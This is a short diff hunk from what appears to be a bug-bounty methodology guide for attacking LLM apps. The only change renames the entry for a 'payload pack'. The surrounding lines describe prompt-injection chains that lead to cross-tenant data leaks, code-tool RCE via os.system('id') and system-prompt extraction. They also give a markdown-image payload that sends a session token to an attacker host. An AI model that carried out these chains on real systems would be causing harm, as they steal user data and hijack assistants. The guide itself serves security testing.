@@ -549,7 +549,7 @@ curl --max-time 30 --connect-timeout 10 -sk -X POST "https://target.com/api/agen
 - **`hunt-idor`** — Chatbots/RAG without per-tenant scoping = IDOR factories. Chain: injection + `get_user`/retrieval → cross-tenant PII, proven with a verifiable B-only artifact.
 - **`hunt-xss`** — Markdown/HTML rendering of model output is an XSS/exfil vehicle (ASI09). Chain: indirect injection → AI emits `![x](attacker?d={session.token})` or `<img onerror>` → cookie/secret exfil to OOB host.
 - **`hunt-rce`** — Code-interpreter / shelltools are RCE-by-design when escape is possible. Chain: injection + code tool → `os.system('id')` → worker RCE.
-- **`security-arsenal`** — LLM Payload Pack: ASCII-smuggling encoder/decoder (Tags block), system-prompt-extract phrases, markdown/tool exfil templates, indirect-injection PDF/HTML carriers.
+- **`cards/route/attack-router`** — LLM Payload Pack: ASCII-smuggling encoder/decoder (Tags block), system-prompt-extract phrases, markdown/tool exfil templates, indirect-injection PDF/HTML carriers.
 - **`triage-validation`** — Enforce the False-Positive Gate: run-twice reproducibility, anchored leak, verifiable cross-tenant artifact, OOB-confirmed exfil. Confabulation and refusal-text are not findings.
 
 
